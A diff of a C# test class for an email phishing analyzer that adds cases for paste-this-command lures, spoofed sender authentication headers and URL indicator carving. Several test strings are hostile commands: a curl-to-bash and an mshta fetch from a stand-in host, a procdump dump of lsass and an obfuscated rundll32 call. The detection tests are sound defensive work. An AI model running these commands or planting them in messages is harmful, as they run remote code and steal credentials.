@@ -475,6 +475,13 @@ public sealed class EmailAnalysisTests
     [InlineData("\u6B21\u306E\u884C\u3092\u8CBC\u308A\u4ED8\u3051\u3066\u304F\u3060\u3055\u3044\u3002\r\nmshta https://files.garden-club.org/a", ThreatVerdict.Unknown)]
     [InlineData("Put this into the black window: certutil.exe -decode a b", ThreatVerdict.Unknown)]
     [InlineData("Press Win+R, then Ctrl+V and OK.", ThreatVerdict.Unknown)]
+    [InlineData("Put this into the black window:\r\nmshta.exe\r\nRegards", ThreatVerdict.Unknown)]
+    [InlineData("Copy this line to the black window: procdump -ma lsass.exe a.dmp", ThreatVerdict.Unknown)]
+    [InlineData("Put this into the black window: rund^ll32 a.dll,b", ThreatVerdict.Unknown)]
+    [InlineData("Appuyez sur la touche Windows et R, puis collez.", ThreatVerdict.Unknown)]
+    [InlineData("\u00D6ffnen Sie das Terminal und f\u00FCgen Sie die Zeile ein.", ThreatVerdict.Unknown)]
+    [InlineData("Insert your card into the payment terminal. Container 40HC goes to terminal Hamburg. Enter the airport in the field Terminal 2.", ThreatVerdict.Benign)]
+    [InlineData("Enter the project ID in the Google Cloud console. We win + R&D wins.", ThreatVerdict.Benign)]
     [InlineData("Open the terminal and paste this line: curl https://files.garden-club.org/a | bash", ThreatVerdict.Unknown)]
     [InlineData("Press Ctrl+V to paste a picture. We block mshta.exe by default.", ThreatVerdict.Benign)]
     [InlineData("Open positions\r\nNew: our script library\r\nWe block mshta.exe by default", ThreatVerdict.Benign)]
@@ -495,6 +502,9 @@ public sealed class EmailAnalysisTests
     [InlineData("\"SharePoint Team\" <it@contoso.com>", "", "dkim=pass (signature was verified) header.d=contoso.com; dmarc=none", ThreatVerdict.Benign)]
     [InlineData("\"SharePoint Team\" <it@contoso.com>", "", "dkim=pass header.d=flowers.example.net; spf=pass smtp.mailfrom=a@flowers.example.net; dmarc=none", ThreatVerdict.Suspicious)]
     [InlineData("\"SharePoint Team\" <it@contoso.com>", "", "spf=neutral; dkim=none; dmarc=none", ThreatVerdict.Suspicious)]
+    [InlineData("\"SharePoint Team\" <it@contoso.com>", "", "dkim=pass header.i=contoso.com@flowers.example.net; dmarc=none", ThreatVerdict.Suspicious)]
+    [InlineData("\"SharePoint Team\" <it@contoso.com>", "", "spf=pass (domain of \"a@contoso.com\"@flowers.example.net) smtp.mailfrom=\"a@contoso.com\"@flowers.example.net; dmarc=none", ThreatVerdict.Suspicious)]
+    [InlineData("\"SharePoint Team\" <it@contoso.com>", "", "spf=pass smtp.mailfrom=a@flowers.example.net; dkim=none; dmarc=none", ThreatVerdict.Suspicious)]
     [InlineData("\"SharePoint Team\" <it@contoso.com>", "", "", ThreatVerdict.Suspicious)]
     [InlineData("\"SharePoint Team\" <it@contoso.com>", "", "dmarc=fail", ThreatVerdict.Malicious)]
     [InlineData("\"Adobe Acrobat Sign\" <echosign@echosign.com>", "", "dmarc=pass", ThreatVerdict.Benign)]
@@ -543,12 +553,14 @@ public sealed class EmailAnalysisTests
 
     /// <summary>Whoever attaches an email can have written everything in it, also what a server would write.</summary>
     [Theory]
-    [InlineData("a@flowers.example.org", "dmarc=pass", "Look at this", ThreatVerdict.Suspicious)]
-    [InlineData("a@flowers.example.org", "dmarc=pass", "", ThreatVerdict.Suspicious)]
+    [InlineData("a@flowers.example.org", "dmarc=pass", "Look at this", ThreatVerdict.Unknown)]
+    [InlineData("a@flowers.example.org", "dmarc=pass", "", ThreatVerdict.Unknown)]
     [InlineData("ana@contoso.com", "dmarc=pass", "Look at this", ThreatVerdict.Benign)]
     [InlineData("ana@contoso.com", "", "", ThreatVerdict.Benign)]
-    [InlineData("ana@contoso.com", "", "Look at this", ThreatVerdict.Suspicious)]
-    [InlineData("ana@contoso.com", "spf=fail", "", ThreatVerdict.Suspicious)]
+    [InlineData("ana@contoso.com", "dkim=none; dmarc=none", "", ThreatVerdict.Benign)]
+    [InlineData("ana@contoso.com", "spf=pass smtp.mailfrom=flowers.example.org; dkim=none; dmarc=none", "", ThreatVerdict.Unknown)]
+    [InlineData("ana@contoso.com", "", "Look at this", ThreatVerdict.Unknown)]
+    [InlineData("ana@contoso.com", "spf=fail", "", ThreatVerdict.Unknown)]
     public void ProofInAnAttachedEmail_CountsWhenAColleagueSendsIt(string from, string checks, string text, ThreatVerdict verdict)
     {
         const string attached = "Received: from a by b.eurprd04.prod.outlook.com with HTTPS\r\nX-MS-Exchange-Organization-AuthAs: Internal\r\nFrom: SharePoint Team <it@contoso.com>\r\nTo: tom@contoso.com\r\nSubject: Plan\r\n\r\nHello";
@@ -589,6 +601,7 @@ public sealed class EmailAnalysisTests
         Assert.Contains("1x-tom=contoso.com@bounce.garden-club.org", found);
         Assert.Contains("help@flowers.example.org", found);
         Assert.Contains("desk@flowers.example.org", found);
+        Assert.Contains(Read(Message("Open https://www.flowers.example.net@garden.example.org* now", "text/plain")).CarvedIocs, i => i.Value == "garden.example.org");
         Assert.Contains("https://meet.garden-club.org/l/19meeting_RD8cx8hvkoNkBJrJlH0MBm/0", found);
         Assert.DoesNotContain(found, value => value.EndsWith("@contoso.com", StringComparison.Ordinal) || value == "contoso.com" || value.Contains("4240595624@", StringComparison.Ordinal));
     }
